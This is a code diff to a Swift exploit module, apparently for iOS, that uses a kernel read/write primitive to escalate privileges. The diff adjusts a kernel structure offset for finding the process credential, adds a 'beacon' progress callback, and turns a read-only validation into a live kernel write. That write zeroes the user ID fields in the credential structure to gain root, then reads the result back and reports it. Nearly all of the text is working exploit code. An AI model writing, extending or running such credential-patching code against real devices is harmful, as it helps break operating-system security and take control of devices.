@@ -98,7 +98,7 @@ enum HZRoot {
     }
 
     /// 尝试用 Terminus 拿到内核读写。返回可上报的报告文本。
-    static func attempt(log: @escaping (String) -> Void) -> String {
+    static func attempt(log: @escaping (String) -> Void, beacon: @escaping (String) -> Void = { _ in }) -> String {
         var out: [String] = []
         func emit(_ s: String) { out.append(s); log(s) }
 
@@ -196,7 +196,7 @@ enum HZRoot {
         for _ in 0..<5 {
             if procRO == 0 { break }
             ucRaw = 0
-            e = krw_kreadbuf(procRO + 0x28, &ucRaw, 8)
+            e = krw_kreadbuf(procRO + 0x30, &ucRaw, 8)
             ucred = e == 0 ? RCDemoPointerForAccess(ucRaw) : 0
             if ucred != 0 { break }
             usleep(20000)
@@ -245,7 +245,16 @@ enum HZRoot {
                 emit(String(format: "Root: sandbox ptr (label+0x10)=0x%016llx", sb))
             }
         }
-        emit("Root: READ-ONLY validation done — no cred/sandbox writes in this build")
+        emit("Root: READ-ONLY validation done")
+        // ===== Step A（本版只做这一步写入）: 只清 cr_uid + cr_ruid（ucred+0x18，8 字节对齐）=====
+        beacon("beacon_A_pre")
+        let w18 = krw_kwrite64(ucred + 0x18, 0)
+        emit("Root: StepA kwrite64(ucred+0x18,0) rc=\(w18)")
+        beacon("beacon_A_written_rc\(w18)")
+        var uidAfter: UInt32 = 0
+        _ = krw_kreadbuf(ucred + 0x18, &uidAfter, 4)
+        emit("Root: StepA readback cr_uid=\(uidAfter) getuid=\(getuid()) euid=\(geteuid())")
+        beacon("beacon_A_readback_uid\(uidAfter)_getuid\(getuid())")
         return out.joined(separator: "\n")
     }
 }
